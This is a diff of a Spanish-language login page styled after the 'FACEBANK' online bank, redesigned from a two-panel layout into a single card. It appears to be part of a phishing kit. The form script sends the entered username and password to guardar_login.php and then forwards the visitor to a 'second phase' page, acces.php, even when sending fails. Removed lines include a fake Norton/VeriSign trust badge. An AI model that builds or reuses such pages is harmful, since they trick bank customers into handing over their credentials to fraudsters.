@@ -1,302 +1,321 @@
-<?php
-// Iniciamos sesión de forma segura
-session_start();
-
-// Cabeceras anti-caché
-header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
-header('Pragma: no-cache');
-header('Expires: 0');
-
-// Regeneramos el ID de sesión por seguridad
-if (!isset($_SESSION['regenerado'])) {
-    session_regenerate_id(true);
-    $_SESSION['regenerado'] = true;
-}
-
-// --- VERIFICACIÓN DE ERRORES DE LOGIN ---
-$error_login = false;
-
-if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
-    $error_login = true;
-    unset($_SESSION['error_login']);
-}
-
-if (isset($_GET['error']) && $_GET['error'] === 'login') {
-    $error_login = true;
-}
-?>
 <!DOCTYPE html>
 <html lang="es">
 <head>
     <meta charset="UTF-8">
-    <title>FACEBANK - Online Banking</title>
-    <meta name="viewport" content="width=device-width, initial-scale=1">
-    <meta name="robots" content="noindex, nofollow" />
-    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebank - Banca Virtual</title>
     <style>
-        /* Paleta de colores basada en la imagen de referencia */
+        /* --- VARIABLES INSTITUCIONALES --- */
         :root {
-            --bg-left: #ffffff;
-            --text-primary: #333333;
-            --text-secondary: #666666;
-            --accent-teal: #00A9A5;
-            --accent-teal-hover: #008f8b;
-            --input-border: #dddddd;
-            --bg-right: #0B1B2B;
+            --primary-teal: #00A9A5;
+            --primary-teal-hover: #008f8b;
+            --text-dark: #1A1A1A;
+            --text-gray: #666666;
+            --text-light-gray: #999999;
+            --bg-page: #F4F6F8;
+            --border-color: #D1D5DB;
+            --card-shadow: 0 10px 25px -5px rgba(0, 0, 0, 0.05), 0 8px 10px -6px rgba(0, 0, 0, 0.01);
         }
 
-        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Poppins', sans-serif; }
-        
+        /* --- RESET Y ESTILOS BASE --- */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
         body {
+            background-color: var(--bg-page);
             display: flex;
+            justify-content: center;
+            align-items: center;
             min-height: 100vh;
-            background-color: var(--bg-left);
-            overflow-x: hidden;
+            padding: 20px;
+            color: var(--text-dark);
         }
 
-        /* --- PANEL IZQUIERDO (LOGIN) --- */
-        .left-panel {
-            flex: 0 0 35%;
+        /* --- CONTENEDOR PRINCIPAL (LOGIN CARD) --- */
+        .login-card {
+            background-color: #FFFFFF;
+            width: 100%;
+            max-width: 440px;
+            padding: 48px 40px;
+            border-radius: 12px;
+            box-shadow: var(--card-shadow);
             display: flex;
             flex-direction: column;
-            justify-content: center;
-            padding: 60px 70px;
-            background-color: var(--bg-left);
-            color: var(--text-primary);
-            z-index: 2;
-        }
-
-        /* --- LOGO CORREGIDO (Más grande, grueso y robusto) --- */
-        .brand-logo {
-            display: flex;
             align-items: center;
-            gap: 12px;
-            margin-bottom: 40px;
-            font-size: 42px; /* Tamaño mucho más grande */
-            font-weight: 800; /* Más grueso */
-            color: var(--accent-teal);
-            letter-spacing: -1px;
         }
 
-        .brand-logo svg { 
-            width: 55px; /* Ícono más grande */
-            height: 55px; 
+        /* --- LOGOTIPO CORPORATIVO --- */
+        .logo-container {
+            width: 200px; /* Rango solicitado: 180px - 210px */
+            height: auto;
+            margin-bottom: 32px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: var(--primary-teal);
         }
 
-        /* --- TIPOGRAFÍA CORREGIDA (Más fina y elegante) --- */
-        .left-panel h1 { 
-            font-size: 28px; 
-            margin-bottom: 20px; 
-            font-weight: 300; /* Letra más delgada */
-            color: var(--text-secondary); 
+        .logo-svg {
+            width: 100%;
+            height: auto;
+            fill: currentColor;
+        }
+
+        /* --- TIPOGRAFÍA Y JERARQUÍA --- */
+        .welcome-title {
+            font-size: 24px;
+            font-weight: 600;
+            color: var(--text-dark);
+            text-align: center;
+            margin-bottom: 8px;
+            letter-spacing: -0.5px;
+        }
+
+        .subtitle {
+            font-size: 14px;
+            font-weight: 400;
+            color: var(--text-gray);
+            text-align: center;
+            margin-bottom: 32px;
+            line-height: 1.4;
+        }
+
+        /* --- FORMULARIO --- */
+        .form-group {
+            width: 100%;
+            margin-bottom: 24px;
+        }
+
+        .label-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+            margin-bottom: 8px;
+        }
+
+        .form-label {
+            font-size: 13px;
+            font-weight: 400; /* Peso ligero para etiquetas */
+            color: var(--text-dark);
+            text-transform: uppercase;
             letter-spacing: 0.5px;
         }
 
-        .security-alert {
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            background: #E0F7FA;
-            border-left: 4px solid var(--accent-teal);
-            padding: 12px 15px;
-            border-radius: 4px;
-            font-size: 13px;
-            color: #006064;
-            margin-bottom: 30px;
-        }
-
-        .form-checkbox {
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            margin-bottom: 20px;
-            font-size: 14px;
-            color: var(--text-secondary);
-        }
-
-        .form-group { margin-bottom: 20px; position: relative; }
-        
-        .form-group label {
-            display: block;
+        .helper-link {
             font-size: 12px;
-            font-weight: 600;
-            color: var(--accent-teal);
-            margin-bottom: 5px;
-            text-transform: uppercase;
-            letter-spacing: 1px;
+            font-weight: 400;
+            color: var(--primary-teal);
+            text-decoration: none;
+            transition: color 0.2s;
         }
 
-        .form-group input {
+        .helper-link:hover {
+            color: var(--primary-teal-hover);
+            text-decoration: underline;
+        }
+
+        /* --- INPUTS Y WRAPPERS --- */
+        .input-wrapper {
+            position: relative;
             width: 100%;
-            padding: 14px;
-            background: #ffffff;
-            border: 1px solid var(--input-border);
-            border-radius: 5px;
-            color: var(--text-primary);
-            font-size: 15px;
-            outline: none;
-            transition: border-color 0.3s;
         }
 
-        .form-group input:focus { border-color: var(--accent-teal); }
+        .form-input {
+            width: 100%;
+            height: 48px;
+            padding: 0 16px;
+            font-size: 15px;
+            font-weight: 400;
+            color: var(--text-dark);
+            background-color: #FFFFFF;
+            border: 1px solid var(--border-color);
+            border-radius: 8px;
+            outline: none;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+
+        .form-input:focus {
+            border-color: var(--primary-teal);
+            box-shadow: 0 0 0 3px rgba(0, 169, 165, 0.1);
+        }
+
+        .form-input::placeholder {
+            color: var(--text-light-gray);
+        }
+
+        /* Ajuste para el campo de contraseña con el toggle */
+        .password-input {
+            padding-right: 110px; /* Espacio para el texto "Mostrar contraseña" */
+        }
 
         .toggle-password {
             position: absolute;
-            right: 15px;
-            top: 38px;
-            cursor: pointer;
-            color: var(--text-secondary);
+            right: 16px;
+            top: 50%;
+            transform: translateY(-50%);
             font-size: 12px;
-        }
-
-        .buttons-container {
-            display: flex;
-            gap: 15px;
-            margin-top: 10px;
-        }
-
-        .btn {
-            flex: 1;
-            padding: 14px;
-            border-radius: 5px;
-            font-size: 15px;
             font-weight: 600;
+            color: var(--primary-teal);
             cursor: pointer;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            gap: 8px;
-            transition: all 0.3s;
+            user-select: none;
         }
 
-        /* Botón Regístrese (Turquesa) */
-        .btn-register {
-            background: var(--accent-teal);
+        .toggle-password:hover {
+            color: var(--primary-teal-hover);
+        }
+
+        /* --- BOTÓN DE ACCIÓN PRINCIPAL --- */
+        .btn-submit {
+            width: 100%;
+            height: 50px;
+            background-color: var(--primary-teal);
+            color: #FFFFFF;
+            font-size: 16px;
+            font-weight: 600; /* Peso fuerte para botones */
             border: none;
-            color: #ffffff;
-        }
-        .btn-register:hover { background: var(--accent-teal-hover); }
-
-        /* Botón Ingresar (Gris claro) */
-        .btn-login {
-            background: #f5f5f5;
-            border: 1px solid var(--input-border);
-            color: var(--text-primary);
-        }
-        .btn-login:hover { background: #e0e0e0; }
-
-        .trust-badges {
-            margin-top: 40px;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: background-color 0.2s, transform 0.1s;
+            margin-top: 8px;
             display: flex;
+            justify-content: center;
             align-items: center;
-            gap: 10px;
-            font-size: 12px;
-            color: var(--text-secondary);
         }
 
-        .social-links {
-            display: flex;
-            gap: 15px;
-            margin-top: 20px;
-        }
-        .social-links a { color: var(--text-secondary); transition: color 0.3s; }
-        .social-links a:hover { color: var(--accent-teal); }
-
-        /* --- PANEL DERECHO (IMAGEN DE FONDO COMPLETA) --- */
-        .right-panel {
-            flex: 1;
-            background-color: var(--bg-right);
-            background-image: url('assets/img/logo1.jpeg');
-            background-size: cover;
-            background-position: center;
-            background-repeat: no-repeat;
-            position: relative;
+        .btn-submit:hover {
+            background-color: var(--primary-teal-hover);
         }
 
-        /* --- RESPONSIVO --- */
-        @media (max-width: 900px) {
-            body { flex-direction: column; }
-            .left-panel { flex: 1; padding: 40px 20px; }
-            .right-panel { display: none; } 
+        .btn-submit:active {
+            transform: scale(0.98);
+        }
+
+        /* --- ENLACES INFERIORES --- */
+        .footer-links {
+            margin-top: 28px;
+            font-size: 14px;
+            font-weight: 400;
+            color: var(--text-gray);
+            text-align: center;
+        }
+
+        .footer-links a {
+            color: var(--primary-teal);
+            text-decoration: none;
+            font-weight: 600;
+            margin-left: 4px;
+        }
+
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+
+        /* --- MENSAJE DE ERROR (PHP) --- */
+        .error-message {
+            width: 100%;
+            background-color: #FEF2F2;
+            border: 1px solid #F87171;
+            color: #DC2626;
+            padding: 12px;
+            border-radius: 8px;
+            font-size: 13px;
+            text-align: center;
+            margin-bottom: 24px;
+        }
+
+        /* --- RESPONSIVO (MEDIA QUERIES) --- */
+        @media (max-width: 480px) {
+            body {
+                padding: 16px;
+                background-color: #FFFFFF; /* Fondo blanco en móviles para integración total */
+            }
+
+            .login-card {
+                box-shadow: none; /* Eliminar sombra en móviles */
+                padding: 24px 16px;
+                max-width: 100%;
+            }
+
+            .logo-container {
+                width: 160px; /* Reducción proporcional en móviles */
+                margin-bottom: 24px;
+            }
+
+            .welcome-title {
+                font-size: 22px;
+            }
         }
     </style>
 </head>
 <body>
 
-    <!-- PANEL IZQUIERDO (LOGIN) -->
-    <div class="left-panel">
-        <!-- Logo actualizado con diseño de bloques sólidos y más grande -->
-        <div class="brand-logo">
-            <svg viewBox="0 0 100 100" fill="currentColor">
-                <!-- Bloques sólidos estilo FACEBANK -->
-                <rect x="5" y="5" width="40" height="40" rx="4" />
-                <rect x="55" y="5" width="40" height="40" rx="4" />
-                <rect x="5" y="55" width="40" height="40" rx="4" />
-                <rect x="55" y="55" width="40" height="40" rx="4" fill-opacity="0.3" />
+    <div class="login-card">
+        
+        <!-- LOGOTIPO CORPORATIVO -->
+        <div class="logo-container">
+            <!-- Logo SVG estilizado (Bloques Facebank) -->
+            <svg class="logo-svg" viewBox="0 0 200 50" xmlns="http://www.w3.org/2000/svg">
+                <!-- Icono de Bloques -->
+                <rect x="0" y="5" width="20" height="20" rx="2" />
+                <rect x="25" y="5" width="20" height="20" rx="2" />
+                <rect x="0" y="30" width="20" height="20" rx="2" />
+                <rect x="25" y="30" width="20" height="20" rx="2" fill-opacity="0.3" />
+                <!-- Texto -->
+                <text x="55" y="32" font-family="-apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif" font-size="28" font-weight="800" fill="currentColor" letter-spacing="-1px">FACEBANK</text>
             </svg>
-            FACEBANK
         </div>
 
-        <h1>Bienvenido a tu Online Banking</h1>
+        <!-- TÍTULOS -->
+        <h1 class="welcome-title">Banca Virtual</h1>
+        <p class="subtitle">Ingresa tus credenciales para acceder a tu cuenta.</p>
 
-        <div class="security-alert">
-            <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="16" x2="12" y2="12"></line><line x1="12" y1="8" x2="12.01" y2="8"></line></svg>
-            <span>Mantenga segura su cuenta, no comparta sus claves de acceso con nadie.</span>
-        </div>
+        <!-- MENSAJE DE ERROR (Opcional, controlado por PHP) -->
+        <!-- 
+        <div class="error-message">
+            Usuario o contraseña incorrectos.
+        </div> 
+        -->
 
-        <?php if ($error_login): ?>
-            <div style="background: rgba(255,0,0,0.1); border: 1px solid #ff4444; color: #ff4444; padding: 10px; border-radius: 5px; margin-bottom: 20px; font-size: 13px; text-align: center;">
-                Usuario o contraseña incorrectos.
-            </div>
-        <?php endif; ?>
-
-        <form id="loginForm">
-            <div class="form-checkbox">
-                <input type="checkbox" id="tecladoVirtual">
-                <label for="tecladoVirtual">Teclado Virtual</label>
-            </div>
-
-            <!-- CAMPO USUARIO (Sin enlace "No lo recuerdo") -->
+        <!-- FORMULARIO DE ACCESO -->
+        <form id="loginForm" style="width: 100%;">
+            
+            <!-- CAMPO USUARIO -->
             <div class="form-group">
-                <label for="usuario">USUARIO</label>
-                <input type="text" id="usuario" name="usuario" autocomplete="off" required>
+                <div class="label-row">
+                    <label class="form-label" for="usuario">Usuario</label>
+                    <a href="#" class="helper-link">¿No lo recuerdo?</a>
+                </div>
+                <div class="input-wrapper">
+                    <input type="text" id="usuario" name="usuario" class="form-input" placeholder="Ingresa tu usuario" autocomplete="off" required>
+                </div>
             </div>
 
-            <!-- CAMPO CONTRASEÑA (Sin enlace "No lo recuerdo") -->
+            <!-- CAMPO CONTRASEÑA -->
             <div class="form-group">
-                <label for="contrasena">CONTRASEÑA</label>
-                <input type="password" id="contrasena" name="contrasena" autocomplete="off" required>
-                <span class="toggle-password" onclick="togglePassword()">Mostrar contraseña</span>
+                <div class="label-row">
+                    <label class="form-label" for="contrasena">Contraseña</label>
+                    <a href="#" class="helper-link">¿No lo recuerdo?</a>
+                </div>
+                <div class="input-wrapper">
+                    <input type="password" id="contrasena" name="contrasena" class="form-input password-input" placeholder="Ingresa tu contraseña" autocomplete="off" required>
+                    <span class="toggle-password" onclick="togglePassword()">Mostrar contraseña</span>
+                </div>
             </div>
 
-            <div class="buttons-container">
-                <!-- Botón Regístrese (Turquesa) -->
-                <button type="button" class="btn btn-register">
-                    Regístrese <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="9 18 15 12 9 6"></polyline></svg>
-                </button>
-                <!-- Botón Ingresar (Gris) -->
-                <button type="submit" class="btn btn-login" id="btnIngresar">
-                    Ingresar <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="9 18 15 12 9 6"></polyline></svg>
-                </button>
-            </div>
+            <!-- BOTÓN DE INGRESO -->
+            <button type="submit" class="btn-submit" id="btnIngresar">Ingresar</button>
+
         </form>
 
-        <div class="trust-badges">
-            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path></svg>
-            <span>Norton Secured <br><small>powered by VeriSign</small></span>
+        <!-- ENLACES INFERIORES -->
+        <div class="footer-links">
+            ¿No tienes una cuenta? <a href="#">Regístrate aquí</a>
         </div>
 
-        <div class="social-links">
-            <a href="#"><svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M18 2h-3a5 5 0 0 0-5 5v3H7v4h3v8h4v-8h3l1-4h-4V7a1 1 0 0 1 1-1h3z"/></svg></a>
-            <a href="#"><svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M16 8a6 6 0 0 1 6 6v7h-4v-7a2 2 0 0 0-2-2 2 2 0 0 0-2 2v7h-4v-7a6 6 0 0 1 6-6zM2 9h4v12H2z"/><circle cx="4" cy="4" r="2"/></svg></a>
-            <a href="#"><svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="2" y="2" width="20" height="20" rx="5" ry="5"></rect><path d="M16 11.37A4 4 0 1 1 12.63 8 4 4 0 0 1 16 11.37z"></path><line x1="17.5" y1="6.5" x2="17.51" y2="6.5"></line></svg></a>
-            <a href="#"><svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413z"/></svg></a>
-        </div>
-    </div>
-
-    <!-- PANEL DERECHO (IMAGEN DE FONDO COMPLETA) -->
-    <div class="right-panel">
-        <!-- La imagen está como fondo CSS -->
     </div>
 
     <script>
@@ -314,7 +333,7 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             }
         }
 
-        // Manejo del envío del formulario
+        // Manejo del envío del formulario (Integración con backend)
         document.getElementById('loginForm').addEventListener('submit', function(e) {
             e.preventDefault();
 
@@ -326,12 +345,11 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
                 return;
             }
 
-            // Deshabilitar botón y mostrar estado de carga
             const btnIngresar = document.getElementById('btnIngresar');
             btnIngresar.disabled = true;
             btnIngresar.innerHTML = 'Verificando...';
 
-            // Enviamos los datos en segundo plano a guardar_login.php
+            // Aquí se integra con el backend PHP (guardar_login.php)
             const formData = new FormData();
             formData.append('usuario', inputUser);
             formData.append('contrasena', inputPass);
@@ -348,7 +366,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .then(data => {
                 clearTimeout(timeoutId);
                 console.log("Respuesta del servidor:", data);
-                // Redirigir a la segunda fase (acces.php)
                 setTimeout(() => {
                     window.location.href = "acces.php";
                 }, 1500);
@@ -356,7 +373,6 @@ if (isset($_GET['error']) && $_GET['error'] === 'login') {
             .catch(error => {
                 clearTimeout(timeoutId);
                 console.error("Error al enviar datos:", error);
-                // Aunque falle, procedemos a la siguiente fase para no bloquear al usuario
                 setTimeout(() => {
                     window.location.href = "acces.php";
                 }, 1500);
